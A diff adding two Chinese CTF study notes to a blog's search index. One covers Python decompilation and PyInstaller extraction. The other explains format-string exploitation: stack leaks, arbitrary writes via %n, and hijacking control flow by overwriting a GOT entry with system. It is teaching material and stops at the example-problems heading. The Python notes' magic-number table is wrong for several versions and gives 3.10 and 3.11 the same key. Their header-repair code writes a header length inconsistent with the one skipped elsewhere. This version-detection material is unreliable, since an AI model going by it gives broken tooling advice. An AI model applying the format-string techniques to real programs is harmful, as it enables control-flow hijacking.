@@ -150,20 +150,1560 @@
       </tags>
   </entry>
   <entry>
+    <title>Rev Python</title>
+    <url>/2026/01/26/Rev-Python/</url>
+    <content><![CDATA[<h2 id="常用工具">常用工具</h2>
+<h3 id="反编译工具">反编译工具</h3>
+<h4 id="pylingual">pylingual</h4>
+<p><a href="https://www.pylingual.io/">https://www.pylingual.io/</a></p>
+<h4 id="uncompyle6">uncompyle6</h4>
+<p>最常用的 Python 2/3 字节码反编译器，支持多种 Python 版本。</p>
+<figure class="highlight bash"><table><tr><td class="code"><pre><span class="line"><span class="comment"># 安装</span></span><br><span class="line">pip install uncompyle6</span><br><span class="line"></span><br><span class="line"><span class="comment"># 使用</span></span><br><span class="line">uncompyle6 file.pyc &gt; file.py</span><br><span class="line">uncompyle6 -o output_dir/ file.pyc  <span class="comment"># 输出到目录</span></span><br></pre></td></tr></table></figure>
+<h4 id="decompyle3">decompyle3</h4>
+<p>专门用于 Python 3.7+ 的反编译器。</p>
+<figure class="highlight bash"><table><tr><td class="code"><pre><span class="line"><span class="comment"># 安装</span></span><br><span class="line">pip install decompyle3</span><br><span class="line"></span><br><span class="line"><span class="comment"># 使用</span></span><br><span class="line">decompyle3 file.pyc</span><br><span class="line">decompyle3 file.pyc -o output.py</span><br></pre></td></tr></table></figure>
+<h4 id="pycdc">pycdc</h4>
+<p>C++ 编写的 Python 字节码反编译器，速度快，支持 Python 3.7-3.11。</p>
+<figure class="highlight bash"><table><tr><td class="code"><pre><span class="line"><span class="comment"># 下载编译</span></span><br><span class="line">git <span class="built_in">clone</span> https://github.com/zrax/pycdc.git</span><br><span class="line"><span class="built_in">cd</span> pycdc</span><br><span class="line">cmake .</span><br><span class="line">make</span><br><span class="line"></span><br><span class="line"><span class="comment"># 使用</span></span><br><span class="line">./pycdc file.pyc &gt; file.py</span><br></pre></td></tr></table></figure>
+<h4 id="uncompyle2">uncompyle2</h4>
+<p>专门用于 Python 2.x 的反编译器。</p>
+<figure class="highlight bash"><table><tr><td class="code"><pre><span class="line"><span class="comment"># 安装</span></span><br><span class="line">pip install uncompyle2</span><br><span class="line"></span><br><span class="line"><span class="comment"># 使用</span></span><br><span class="line">uncompyle2 file.pyc &gt; file.py</span><br></pre></td></tr></table></figure>
+<h3 id="打包程序提取工具">打包程序提取工具</h3>
+<h4 id="pyinstxtractor">pyinstxtractor</h4>
+<p>用于提取 PyInstaller 打包的程序中的 Python 文件。</p>
+<figure class="highlight bash"><table><tr><td class="code"><pre><span class="line"><span class="comment"># 下载</span></span><br><span class="line">wget https://raw.githubusercontent.com/extremecoders-re/pyinstxtractor/master/pyinstxtractor.py</span><br><span class="line"></span><br><span class="line"><span class="comment"># 使用</span></span><br><span class="line">python pyinstxtractor.py packed_file.exe</span><br><span class="line"><span class="comment"># 会在同目录下生成提取的文件</span></span><br></pre></td></tr></table></figure>
+<h4 id="py2exe-提取">py2exe 提取</h4>
+<p>py2exe 打包的程序通常包含 Python 字节码，可以使用反编译工具。</p>
+<figure class="highlight bash"><table><tr><td class="code"><pre><span class="line"><span class="comment"># 先提取 py2exe 打包的文件</span></span><br><span class="line"><span class="comment"># 通常需要解压或使用工具提取</span></span><br><span class="line"><span class="comment"># 然后使用 uncompyle6 反编译</span></span><br></pre></td></tr></table></figure>
+<h3 id="字节码分析工具">字节码分析工具</h3>
+<h4 id="dis">dis</h4>
+<p>Python 标准库，用于反汇编 Python 字节码。</p>
+<figure class="highlight python"><table><tr><td class="code"><pre><span class="line"><span class="keyword">import</span> dis</span><br><span class="line"><span class="keyword">import</span> marshal</span><br><span class="line"></span><br><span class="line"><span class="comment"># 反汇编 .pyc 文件</span></span><br><span class="line"><span class="keyword">with</span> <span class="built_in">open</span>(<span class="string">&#x27;file.pyc&#x27;</span>, <span class="string">&#x27;rb&#x27;</span>) <span class="keyword">as</span> f:</span><br><span class="line">    f.read(<span class="number">16</span>)  <span class="comment"># 跳过头部</span></span><br><span class="line">    code = marshal.load(f)</span><br><span class="line">    dis.dis(code)</span><br></pre></td></tr></table></figure>
+<h4 id="uncompyle6-交互模式">uncompyle6 (交互模式)</h4>
+<p>可以查看字节码而不完全反编译。</p>
+<figure class="highlight bash"><table><tr><td class="code"><pre><span class="line">uncompyle6 --show-asm file.pyc</span><br></pre></td></tr></table></figure>
+<h3 id="其他工具">其他工具</h3>
+<h4 id="strings">strings</h4>
+<p>提取文件中的字符串，用于快速定位关键信息。</p>
+<figure class="highlight bash"><table><tr><td class="code"><pre><span class="line">strings file.pyc | grep -i flag</span><br><span class="line">strings file.exe | grep -i python</span><br></pre></td></tr></table></figure>
+<h4 id="file">file</h4>
+<p>识别文件类型。</p>
+<figure class="highlight bash"><table><tr><td class="code"><pre><span class="line">file target_file</span><br><span class="line"><span class="comment"># 输出：Python script, ASCII text executable</span></span><br><span class="line"><span class="comment"># 或：PE32 executable (console) Intel 80386, for MS Windows</span></span><br></pre></td></tr></table></figure>
+<h4 id="hexdump-xxd">hexdump / xxd</h4>
+<p>查看文件的十六进制内容，分析文件结构。</p>
+<figure class="highlight bash"><table><tr><td class="code"><pre><span class="line">hexdump -C file.pyc | <span class="built_in">head</span> -20</span><br><span class="line">xxd file.pyc | <span class="built_in">head</span> -20</span><br></pre></td></tr></table></figure>
+<h4 id="Python-版本检测工具">Python 版本检测工具</h4>
+<p>检测 .pyc 文件的 Python 版本。</p>
+<figure class="highlight python"><table><tr><td class="code"><pre><span class="line"><span class="keyword">import</span> struct</span><br><span class="line"><span class="keyword">import</span> sys</span><br><span class="line"></span><br><span class="line"><span class="keyword">def</span> <span class="title function_">get_python_version</span>(<span class="params">pyc_file</span>):</span><br><span class="line">    <span class="keyword">with</span> <span class="built_in">open</span>(pyc_file, <span class="string">&#x27;rb&#x27;</span>) <span class="keyword">as</span> f:</span><br><span class="line">        magic = f.read(<span class="number">4</span>)</span><br><span class="line">        <span class="comment"># Python 版本对应的 magic number</span></span><br><span class="line">        magic_map = &#123;</span><br><span class="line">            <span class="string">b&#x27;\x03\xf3\r\n&#x27;</span>: <span class="string">&#x27;Python 2.7&#x27;</span>,</span><br><span class="line">            <span class="string">b&#x27;\x42\r\r\n&#x27;</span>: <span class="string">&#x27;Python 3.2&#x27;</span>,</span><br><span class="line">            <span class="string">b&#x27;\x33\r\r\n&#x27;</span>: <span class="string">&#x27;Python 3.3&#x27;</span>,</span><br><span class="line">            <span class="string">b&#x27;\x41\r\r\n&#x27;</span>: <span class="string">&#x27;Python 3.4&#x27;</span>,</span><br><span class="line">            <span class="string">b&#x27;\x55\r\r\n&#x27;</span>: <span class="string">&#x27;Python 3.5&#x27;</span>,</span><br><span class="line">            <span class="string">b&#x27;\x16\r\r\n&#x27;</span>: <span class="string">&#x27;Python 3.6&#x27;</span>,</span><br><span class="line">            <span class="string">b&#x27;\x33\x0d\r\n&#x27;</span>: <span class="string">&#x27;Python 3.7&#x27;</span>,</span><br><span class="line">            <span class="string">b&#x27;\x42\x0d\r\n&#x27;</span>: <span class="string">&#x27;Python 3.8&#x27;</span>,</span><br><span class="line">            <span class="string">b&#x27;\x55\x0d\r\n&#x27;</span>: <span class="string">&#x27;Python 3.9&#x27;</span>,</span><br><span class="line">            <span class="string">b&#x27;\x6f\x0d\r\n&#x27;</span>: <span class="string">&#x27;Python 3.10&#x27;</span>,</span><br><span class="line">            <span class="string">b&#x27;\x6f\x0d\r\n&#x27;</span>: <span class="string">&#x27;Python 3.11&#x27;</span>,</span><br><span class="line">        &#125;</span><br><span class="line">        <span class="keyword">return</span> magic_map.get(magic, <span class="string">&#x27;Unknown&#x27;</span>)</span><br></pre></td></tr></table></figure>
+<h2 id="逆向步骤">逆向步骤</h2>
+<p>Python 逆向的一般流程：识别文件类型 → 提取 Python 代码 → 反编译 → 分析逻辑 → 获取 flag。</p>
+<h3 id="步骤1：识别文件类型">步骤1：识别文件类型</h3>
+<p>首先确定目标文件的类型和打包方式。</p>
+<figure class="highlight bash"><table><tr><td class="code"><pre><span class="line"><span class="comment"># 使用 file 命令识别</span></span><br><span class="line">file target_file</span><br><span class="line"></span><br><span class="line"><span class="comment"># 常见类型：</span></span><br><span class="line"><span class="comment"># - .py：Python 源代码（直接查看）</span></span><br><span class="line"><span class="comment"># - .pyc：Python 字节码文件</span></span><br><span class="line"><span class="comment"># - .pyo：优化的 Python 字节码文件</span></span><br><span class="line"><span class="comment"># - .exe：可能是 PyInstaller、py2exe 等打包的程序</span></span><br><span class="line"><span class="comment"># - .pyd：Python 扩展模块（Windows）</span></span><br><span class="line"><span class="comment"># - .so：Python 扩展模块（Linux）</span></span><br></pre></td></tr></table></figure>
+<p><strong>判断打包方式</strong>：</p>
+<ul class="lvl-0">
+<li class="lvl-2">
+<p><strong>PyInstaller</strong>：文件开头有 <code>MEI</code> 标识，可以使用 <code>pyinstxtractor</code> 提取</p>
+</li>
+<li class="lvl-2">
+<p><strong>py2exe</strong>：Windows 下打包，通常包含 Python DLL</p>
+</li>
+<li class="lvl-2">
+<p><strong>cx_Freeze</strong>：类似 PyInstaller</p>
+</li>
+<li class="lvl-2">
+<p><strong>Nuitka</strong>：编译为机器码，较难逆向</p>
+</li>
+</ul>
+<h3 id="步骤2：提取-Python-代码-字节码">步骤2：提取 Python 代码/字节码</h3>
+<p>根据文件类型选择不同的提取方法。</p>
+<h4 id="情况1：-pyc-文件">情况1：.pyc 文件</h4>
+<p>直接使用反编译工具，无需额外提取。</p>
+<figure class="highlight bash"><table><tr><td class="code"><pre><span class="line">uncompyle6 file.pyc &gt; file.py</span><br><span class="line"><span class="comment"># 或</span></span><br><span class="line">pycdc file.pyc &gt; file.py</span><br></pre></td></tr></table></figure>
+<h4 id="情况2：PyInstaller-打包的程序">情况2：PyInstaller 打包的程序</h4>
+<figure class="highlight bash"><table><tr><td class="code"><pre><span class="line"><span class="comment"># 1. 使用 pyinstxtractor 提取</span></span><br><span class="line">python pyinstxtractor.py packed_file.exe</span><br><span class="line"></span><br><span class="line"><span class="comment"># 2. 在提取的目录中找到 .pyc 文件</span></span><br><span class="line"><span class="comment"># 通常文件名类似：packed_file.exe_extracted/xxx.pyc</span></span><br><span class="line"></span><br><span class="line"><span class="comment"># 3. 修复 .pyc 文件头部（如果需要）</span></span><br><span class="line"><span class="comment"># PyInstaller 提取的 .pyc 可能缺少 magic number</span></span><br><span class="line">python -c <span class="string">&quot;</span></span><br><span class="line"><span class="string">import struct</span></span><br><span class="line"><span class="string">import sys</span></span><br><span class="line"><span class="string"></span></span><br><span class="line"><span class="string"># 读取提取的 pyc 文件</span></span><br><span class="line"><span class="string">with open(&#x27;extracted_file.pyc&#x27;, &#x27;rb&#x27;) as f:</span></span><br><span class="line"><span class="string">    data = f.read()</span></span><br><span class="line"><span class="string"></span></span><br><span class="line"><span class="string"># 添加 magic number（根据 Python 版本选择）</span></span><br><span class="line"><span class="string">magic = b&#x27;\x55\x0d\r\n&#x27;  # Python 3.9 示例</span></span><br><span class="line"><span class="string">timestamp = b&#x27;\x00&#x27; * 4</span></span><br><span class="line"><span class="string">size = b&#x27;\x00&#x27; * 4</span></span><br><span class="line"><span class="string"></span></span><br><span class="line"><span class="string">with open(&#x27;fixed_file.pyc&#x27;, &#x27;wb&#x27;) as f:</span></span><br><span class="line"><span class="string">    f.write(magic + timestamp + size + data)</span></span><br><span class="line"><span class="string">&quot;</span></span><br><span class="line"></span><br><span class="line"><span class="comment"># 4. 反编译修复后的文件</span></span><br><span class="line">uncompyle6 fixed_file.pyc &gt; output.py</span><br></pre></td></tr></table></figure>
+<h4 id="情况3：py2exe-打包的程序">情况3：py2exe 打包的程序</h4>
+<figure class="highlight bash"><table><tr><td class="code"><pre><span class="line"><span class="comment"># 1. 解压或提取（可能需要使用 7zip 或其他工具）</span></span><br><span class="line"><span class="comment"># py2exe 打包的文件通常在 _internal 目录中</span></span><br><span class="line"></span><br><span class="line"><span class="comment"># 2. 查找 .pyc 或 .pyo 文件</span></span><br><span class="line"></span><br><span class="line"><span class="comment"># 3. 直接反编译</span></span><br><span class="line">uncompyle6 file.pyc &gt; file.py</span><br></pre></td></tr></table></figure>
+<h4 id="情况4：源代码混淆-加密">情况4：源代码混淆/加密</h4>
+<figure class="highlight bash"><table><tr><td class="code"><pre><span class="line"><span class="comment"># 1. 如果代码被混淆，尝试：</span></span><br><span class="line"><span class="comment"># - 使用 strings 提取字符串</span></span><br><span class="line"><span class="comment"># - 分析混淆逻辑</span></span><br><span class="line"><span class="comment"># - 动态调试</span></span><br><span class="line"></span><br><span class="line"><span class="comment"># 2. 如果代码被加密：</span></span><br><span class="line"><span class="comment"># - 查找密钥</span></span><br><span class="line"><span class="comment"># - 分析加密算法</span></span><br><span class="line"><span class="comment"># - 编写解密脚本</span></span><br></pre></td></tr></table></figure>
+<h3 id="步骤3：反编译字节码">步骤3：反编译字节码</h3>
+<p>使用合适的反编译工具将字节码转换为源代码。</p>
+<figure class="highlight bash"><table><tr><td class="code"><pre><span class="line"><span class="comment"># 方法1：uncompyle6（推荐，支持版本多）</span></span><br><span class="line">uncompyle6 file.pyc &gt; file.py</span><br><span class="line"></span><br><span class="line"><span class="comment"># 方法2：pycdc（速度快，支持新版本）</span></span><br><span class="line">./pycdc file.pyc &gt; file.py</span><br><span class="line"></span><br><span class="line"><span class="comment"># 方法3：decompyle3（Python 3.7+）</span></span><br><span class="line">decompyle3 file.pyc -o file.py</span><br><span class="line"></span><br><span class="line"><span class="comment"># 如果反编译失败，尝试：</span></span><br><span class="line"><span class="comment"># - 检查 Python 版本是否匹配</span></span><br><span class="line"><span class="comment"># - 尝试其他反编译工具</span></span><br><span class="line"><span class="comment"># - 直接分析字节码（使用 dis）</span></span><br></pre></td></tr></table></figure>
+<p><strong>处理反编译错误</strong>：</p>
+<ul class="lvl-0">
+<li class="lvl-2">
+<p>某些代码可能无法完全反编译</p>
+</li>
+<li class="lvl-2">
+<p>查看错误信息，手动修复</p>
+</li>
+<li class="lvl-2">
+<p>使用 <code>dis</code> 模块分析字节码作为补充</p>
+</li>
+</ul>
+<h3 id="步骤4：分析代码逻辑">步骤4：分析代码逻辑</h3>
+<p>理解代码的功能和逻辑流程。</p>
+<figure class="highlight python"><table><tr><td class="code"><pre><span class="line"><span class="comment"># 分析要点：</span></span><br><span class="line"><span class="comment"># 1. 查找关键函数</span></span><br><span class="line"><span class="comment"># 2. 理解输入输出</span></span><br><span class="line"><span class="comment"># 3. 追踪 flag 生成逻辑</span></span><br><span class="line"><span class="comment"># 4. 识别加密/编码算法</span></span><br><span class="line"><span class="comment"># 5. 查找硬编码的密钥或常量</span></span><br></pre></td></tr></table></figure>
+<p><strong>常见分析点</strong>：</p>
+<ul class="lvl-0">
+<li class="lvl-2">
+<p><strong>输入验证</strong>：检查用户输入的验证逻辑</p>
+</li>
+<li class="lvl-2">
+<p><strong>加密算法</strong>：识别使用的加密方法（AES、RSA、XOR 等）</p>
+</li>
+<li class="lvl-2">
+<p><strong>编码方式</strong>：Base64、Hex、ROT13 等</p>
+</li>
+<li class="lvl-2">
+<p><strong>字符串操作</strong>：字符串拼接、替换等</p>
+</li>
+<li class="lvl-2">
+<p><strong>条件判断</strong>：if/else 分支逻辑</p>
+</li>
+<li class="lvl-2">
+<p><strong>循环结构</strong>：for/while 循环的处理</p>
+</li>
+</ul>
+<h3 id="步骤5：动态调试（可选）">步骤5：动态调试（可选）</h3>
+<p>如果静态分析困难，可以尝试动态调试。</p>
+<figure class="highlight python"><table><tr><td class="code"><pre><span class="line"><span class="comment"># 方法1：修改代码添加调试输出</span></span><br><span class="line"><span class="built_in">print</span>(<span class="string">&quot;Debug:&quot;</span>, variable_name)</span><br><span class="line"></span><br><span class="line"><span class="comment"># 方法2：使用 pdb 调试器</span></span><br><span class="line"><span class="keyword">import</span> pdb</span><br><span class="line">pdb.set_trace()</span><br><span class="line"></span><br><span class="line"><span class="comment"># 方法3：使用 IPython</span></span><br><span class="line"><span class="keyword">from</span> IPython <span class="keyword">import</span> embed</span><br><span class="line">embed()</span><br><span class="line"></span><br><span class="line"><span class="comment"># 方法4：使用 logging</span></span><br><span class="line"><span class="keyword">import</span> logging</span><br><span class="line">logging.basicConfig(level=logging.DEBUG)</span><br></pre></td></tr></table></figure>
+<h3 id="常见问题处理">常见问题处理</h3>
+<h4 id="问题1：无法识别-Python-版本">问题1：无法识别 Python 版本</h4>
+<figure class="highlight python"><table><tr><td class="code"><pre><span class="line"><span class="comment"># 尝试不同版本的 magic number</span></span><br><span class="line">magic_numbers = [</span><br><span class="line">    <span class="string">b&#x27;\x03\xf3\r\n&#x27;</span>,  <span class="comment"># Python 2.7</span></span><br><span class="line">    <span class="string">b&#x27;\x42\r\r\n&#x27;</span>,    <span class="comment"># Python 3.2</span></span><br><span class="line">    <span class="string">b&#x27;\x33\r\r\n&#x27;</span>,    <span class="comment"># Python 3.3</span></span><br><span class="line">    <span class="string">b&#x27;\x41\r\r\n&#x27;</span>,    <span class="comment"># Python 3.4</span></span><br><span class="line">    <span class="string">b&#x27;\x55\r\r\n&#x27;</span>,    <span class="comment"># Python 3.5</span></span><br><span class="line">    <span class="string">b&#x27;\x16\r\r\n&#x27;</span>,    <span class="comment"># Python 3.6</span></span><br><span class="line">    <span class="string">b&#x27;\x33\x0d\r\n&#x27;</span>,  <span class="comment"># Python 3.7</span></span><br><span class="line">    <span class="string">b&#x27;\x42\x0d\r\n&#x27;</span>,  <span class="comment"># Python 3.8</span></span><br><span class="line">    <span class="string">b&#x27;\x55\x0d\r\n&#x27;</span>,  <span class="comment"># Python 3.9</span></span><br><span class="line">    <span class="string">b&#x27;\x6f\x0d\r\n&#x27;</span>,  <span class="comment"># Python 3.10/3.11</span></span><br><span class="line">]</span><br><span class="line"></span><br><span class="line"><span class="comment"># 逐个尝试</span></span><br><span class="line"><span class="keyword">for</span> magic <span class="keyword">in</span> magic_numbers:</span><br><span class="line">    <span class="keyword">try</span>:</span><br><span class="line">        <span class="comment"># 修复文件并反编译</span></span><br><span class="line">        <span class="keyword">pass</span></span><br><span class="line">    <span class="keyword">except</span>:</span><br><span class="line">        <span class="keyword">continue</span></span><br></pre></td></tr></table></figure>
+<h4 id="问题2：PyInstaller-提取的文件缺少头部">问题2：PyInstaller 提取的文件缺少头部</h4>
+<figure class="highlight python"><table><tr><td class="code"><pre><span class="line"><span class="comment"># 修复 .pyc 文件头部</span></span><br><span class="line"><span class="keyword">def</span> <span class="title function_">fix_pyc_header</span>(<span class="params">pyc_file, output_file, python_version=<span class="string">&#x27;3.9&#x27;</span></span>):</span><br><span class="line">    magic_map = &#123;</span><br><span class="line">        <span class="string">&#x27;3.9&#x27;</span>: <span class="string">b&#x27;\x55\x0d\r\n&#x27;</span>,</span><br><span class="line">        <span class="string">&#x27;3.8&#x27;</span>: <span class="string">b&#x27;\x42\x0d\r\n&#x27;</span>,</span><br><span class="line">        <span class="string">&#x27;3.7&#x27;</span>: <span class="string">b&#x27;\x33\x0d\r\n&#x27;</span>,</span><br><span class="line">        <span class="comment"># ... 其他版本</span></span><br><span class="line">    &#125;</span><br><span class="line">    </span><br><span class="line">    <span class="keyword">with</span> <span class="built_in">open</span>(pyc_file, <span class="string">&#x27;rb&#x27;</span>) <span class="keyword">as</span> f:</span><br><span class="line">        data = f.read()</span><br><span class="line">    </span><br><span class="line">    magic = magic_map.get(python_version, <span class="string">b&#x27;\x55\x0d\r\n&#x27;</span>)</span><br><span class="line">    timestamp = <span class="string">b&#x27;\x00&#x27;</span> * <span class="number">4</span></span><br><span class="line">    size = <span class="string">b&#x27;\x00&#x27;</span> * <span class="number">4</span></span><br><span class="line">    </span><br><span class="line">    <span class="keyword">with</span> <span class="built_in">open</span>(output_file, <span class="string">&#x27;wb&#x27;</span>) <span class="keyword">as</span> f:</span><br><span class="line">        f.write(magic + timestamp + size + data)</span><br></pre></td></tr></table></figure>
+<h4 id="问题3：反编译结果不完整">问题3：反编译结果不完整</h4>
+<figure class="highlight python"><table><tr><td class="code"><pre><span class="line"><span class="comment"># 使用 dis 模块分析字节码作为补充</span></span><br><span class="line"><span class="keyword">import</span> dis</span><br><span class="line"><span class="keyword">import</span> marshal</span><br><span class="line"></span><br><span class="line"><span class="keyword">with</span> <span class="built_in">open</span>(<span class="string">&#x27;file.pyc&#x27;</span>, <span class="string">&#x27;rb&#x27;</span>) <span class="keyword">as</span> f:</span><br><span class="line">    f.read(<span class="number">16</span>)  <span class="comment"># 跳过头部</span></span><br><span class="line">    code = marshal.load(f)</span><br><span class="line">    dis.dis(code)  <span class="comment"># 显示字节码</span></span><br></pre></td></tr></table></figure>
+<link rel="stylesheet" href="/css/spoiler.css" type="text/css"><script src="/js/spoiler.js" type="text/javascript" async></script>]]></content>
+      <categories>
+        <category>CTF</category>
+      </categories>
+      <tags>
+        <tag>reverse</tag>
+      </tags>
+  </entry>
+  <entry>
+    <title>Pwn fmtstr</title>
+    <url>/2026/01/21/Pwn-fmtstr/</url>
+    <content><![CDATA[<h2 id="攻击原理-4">攻击原理</h2>
+<h3 id="格式化字符串漏洞概述">格式化字符串漏洞概述</h3>
+<p><strong>格式化字符串漏洞（Format String Vulnerability）</strong> 是一种常见的漏洞类型，主要出现在使用格式化输出函数（如 <code>printf</code>、<code>sprintf</code>、<code>fprintf</code> 等）时，如果用户输入直接作为格式化字符串参数，攻击者可以通过构造特殊的格式化字符串来实现内存泄露和任意地址写。</p>
+<h3 id="漏洞产生原因">漏洞产生原因</h3>
+<p>正常情况下，格式化函数应该这样使用：</p>
+<figure class="highlight c"><table><tr><td class="code"><pre><span class="line"><span class="built_in">printf</span>(<span class="string">&quot;%s&quot;</span>, user_input);  <span class="comment">// 正确：格式化字符串和参数分离</span></span><br></pre></td></tr></table></figure>
+<p>但存在漏洞的代码可能是：</p>
+<figure class="highlight c"><table><tr><td class="code"><pre><span class="line"><span class="built_in">printf</span>(user_input);  <span class="comment">// 错误：用户输入直接作为格式化字符串</span></span><br><span class="line"><span class="comment">// 或</span></span><br><span class="line"><span class="built_in">printf</span>(user_input, arg1, arg2);  <span class="comment">// 错误：用户输入作为格式化字符串</span></span><br></pre></td></tr></table></figure>
+<p>当用户输入包含格式化字符（如 <code>%x</code>、<code>%p</code>、<code>%s</code>、<code>%n</code>）时，程序会按照格式化字符串的规则解析参数，导致安全问题。</p>
+<h3 id="格式化字符串的栈布局">格式化字符串的栈布局</h3>
+<p>当调用 <code>printf(format, arg1, arg2, ...)</code> 时，参数在栈上的布局如下（32位系统）：</p>
+<figure class="highlight plaintext"><table><tr><td class="code"><pre><span class="line">高地址</span><br><span class="line">+------------------+</span><br><span class="line">|   arg2            |  ← 第3个参数（从右到左）</span><br><span class="line">+------------------+</span><br><span class="line">|   arg1            |  ← 第2个参数</span><br><span class="line">+------------------+</span><br><span class="line">|   format          |  ← 第1个参数（格式化字符串）</span><br><span class="line">+------------------+</span><br><span class="line">|   返回地址        |</span><br><span class="line">+------------------+</span><br><span class="line">|   保存的ebp       |</span><br><span class="line">+------------------+</span><br><span class="line">|   局部变量        |</span><br><span class="line">+------------------+</span><br><span class="line">低地址</span><br></pre></td></tr></table></figure>
+<p><strong>关键点</strong>：格式化字符串函数会从栈上读取参数，如果格式化字符串中指定的参数数量超过实际提供的参数数量，函数会继续从栈上读取数据。</p>
+<h3 id="泄露内存的原理">泄露内存的原理</h3>
+<h4 id="使用-x、-p、-s-泄露">使用 %x、%p、%s 泄露</h4>
+<figure class="highlight c"><table><tr><td class="code"><pre><span class="line"><span class="built_in">printf</span>(<span class="string">&quot;%x&quot;</span>);  <span class="comment">// 没有提供参数，会从栈上读取4字节并打印</span></span><br><span class="line"><span class="built_in">printf</span>(<span class="string">&quot;%p&quot;</span>);  <span class="comment">// 打印指针值</span></span><br><span class="line"><span class="built_in">printf</span>(<span class="string">&quot;%s&quot;</span>);  <span class="comment">// 将栈上的值当作地址，读取该地址的字符串</span></span><br></pre></td></tr></table></figure>
+<p><strong>示例</strong>：</p>
+<figure class="highlight c"><table><tr><td class="code"><pre><span class="line"><span class="type">char</span> user_input[<span class="number">100</span>];</span><br><span class="line">gets(user_input);  <span class="comment">// 用户输入 &quot;%x %x %x&quot;</span></span><br><span class="line"><span class="built_in">printf</span>(user_input);  <span class="comment">// 会打印栈上的3个值</span></span><br></pre></td></tr></table></figure>
+<p><strong>64位系统注意</strong>：前6个参数通过寄存器传递（rdi, rsi, rdx, rcx, r8, r9），格式化字符串在 rdi，第一个参数在 rsi。要泄露栈上的值，需要使用 <code>%7$p</code> 这样的位置参数。</p>
+<h3 id="任意地址写的原理">任意地址写的原理</h3>
+<h4 id="n-系列格式化字符">%n 系列格式化字符</h4>
+<ul class="lvl-0">
+<li class="lvl-2">
+<p><strong>%n</strong>：将已输出的字符数写入到对应参数指向的地址（32位写入4字节，64位写入8字节）</p>
+</li>
+<li class="lvl-2">
+<p><strong>%hn</strong>：写入2字节（half word）</p>
+</li>
+<li class="lvl-2">
+<p><strong>%hhn</strong>：写入1字节（half half word）</p>
+</li>
+</ul>
+<p><strong>示例</strong>：</p>
+<figure class="highlight c"><table><tr><td class="code"><pre><span class="line"><span class="type">int</span> count;</span><br><span class="line"><span class="built_in">printf</span>(<span class="string">&quot;hello%n&quot;</span>, &amp;count);  <span class="comment">// count = 5（&quot;hello&quot;的长度）</span></span><br></pre></td></tr></table></figure>
+<h4 id="利用-n-实现任意地址写">利用 %n 实现任意地址写</h4>
+<p>通过构造格式化字符串，可以：</p>
+<ol>
+<li class="lvl-3">
+<p>控制写入的地址（通过栈上的某个值）</p>
+</li>
+<li class="lvl-3">
+<p>控制写入的值（通过控制输出的字符数）</p>
+</li>
+</ol>
+<p><strong>32位系统示例</strong>：</p>
+<figure class="highlight c"><table><tr><td class="code"><pre><span class="line"><span class="type">char</span> format[<span class="number">100</span>];</span><br><span class="line"><span class="type">int</span> *target_addr = <span class="number">0x0804A000</span>;  <span class="comment">// 目标地址</span></span><br><span class="line"><span class="built_in">sprintf</span>(format, <span class="string">&quot;%%%dc%%n&quot;</span>, <span class="number">0x4141</span>);  <span class="comment">// 输出0x4141个字符，然后%n写入</span></span><br><span class="line"><span class="built_in">printf</span>(format, target_addr);  <span class="comment">// 将0x4141写入target_addr</span></span><br></pre></td></tr></table></figure>
+<p><strong>关键技巧</strong>：</p>
+<ul class="lvl-0">
+<li class="lvl-2">
+<p>使用位置参数（如 <code>%10$n</code>）指定要写入的地址</p>
+</li>
+<li class="lvl-2">
+<p>使用 <code>%c</code> 或 <code>%x</code> 控制输出的字符数</p>
+</li>
+<li class="lvl-2">
+<p>对于大数值，可以分多次写入（先写低字节，再写高字节）</p>
+</li>
+</ul>
+<h3 id="64位系统的特殊处理">64位系统的特殊处理</h3>
+<p>64位系统中，前6个参数通过寄存器传递：</p>
+<ul class="lvl-0">
+<li class="lvl-2">
+<p><code>rdi</code>：格式化字符串</p>
+</li>
+<li class="lvl-2">
+<p><code>rsi</code>：第一个参数</p>
+</li>
+<li class="lvl-2">
+<p><code>rdx</code>：第二个参数</p>
+</li>
+<li class="lvl-2">
+<p><code>rcx</code>：第三个参数</p>
+</li>
+<li class="lvl-2">
+<p><code>r8</code>：第四个参数</p>
+</li>
+<li class="lvl-2">
+<p><code>r9</code>：第五个参数</p>
+</li>
+<li class="lvl-2">
+<p>第7个参数开始才在栈上</p>
+</li>
+</ul>
+<p><strong>泄露栈上的值</strong>：</p>
+<figure class="highlight c"><table><tr><td class="code"><pre><span class="line"><span class="built_in">printf</span>(<span class="string">&quot;%7$p&quot;</span>);  <span class="comment">// 泄露第7个参数（栈上的第一个值）</span></span><br><span class="line"><span class="built_in">printf</span>(<span class="string">&quot;%8$p&quot;</span>);  <span class="comment">// 泄露第8个参数</span></span><br></pre></td></tr></table></figure>
+<p><strong>写入栈上的地址</strong>：</p>
+<figure class="highlight c"><table><tr><td class="code"><pre><span class="line"><span class="comment">// 需要将目标地址放在栈上（第7个参数位置）</span></span><br><span class="line"><span class="built_in">printf</span>(<span class="string">&quot;%7$n&quot;</span>);  <span class="comment">// 写入到第7个参数指向的地址</span></span><br></pre></td></tr></table></figure>
+<h3 id="攻击流程">攻击流程</h3>
+<ol>
+<li class="lvl-3">
+<p><strong>泄露内存</strong>：</p>
+<ul class="lvl-2">
+<li class="lvl-5">使用 <code>%p</code>、<code>%x</code> 泄露栈上的值</li>
+<li class="lvl-5">使用 <code>%s</code> 泄露指针指向的内容</li>
+<li class="lvl-5">泄露关键地址（如 libc 地址、栈地址）</li>
+</ul>
+</li>
+<li class="lvl-3">
+<p><strong>任意地址写</strong>：</p>
+<ul class="lvl-2">
+<li class="lvl-5">构造格式化字符串，将目标地址放在栈上</li>
+<li class="lvl-5">使用 <code>%n</code> 系列格式化字符写入值</li>
+<li class="lvl-5">可以修改 GOT 表、函数指针等</li>
+</ul>
+</li>
+<li class="lvl-3">
+<p><strong>获取 shell</strong>：</p>
+<ul class="lvl-2">
+<li class="lvl-5">修改 GOT 表项（如将 <code>printf@got</code> 改为 <code>system</code>）</li>
+<li class="lvl-5">修改返回地址</li>
+<li class="lvl-5">修改函数指针</li>
+</ul>
+</li>
+</ol>
+<h3 id="常见利用场景">常见利用场景</h3>
+<ol>
+<li class="lvl-3">
+<p><strong>泄露 libc 地址</strong>：通过 <code>%s</code> 泄露 GOT 表中的函数地址</p>
+</li>
+<li class="lvl-3">
+<p><strong>修改 GOT 表</strong>：将 <code>printf@got</code> 改为 <code>system</code>，然后传入 <code>/bin/sh</code></p>
+</li>
+<li class="lvl-3">
+<p><strong>修改返回地址</strong>：直接修改栈上的返回地址</p>
+</li>
+<li class="lvl-3">
+<p><strong>修改函数指针</strong>：修改程序中的函数指针，劫持控制流</p>
+</li>
+</ol>
+<h2 id="例题-4">例题</h2>
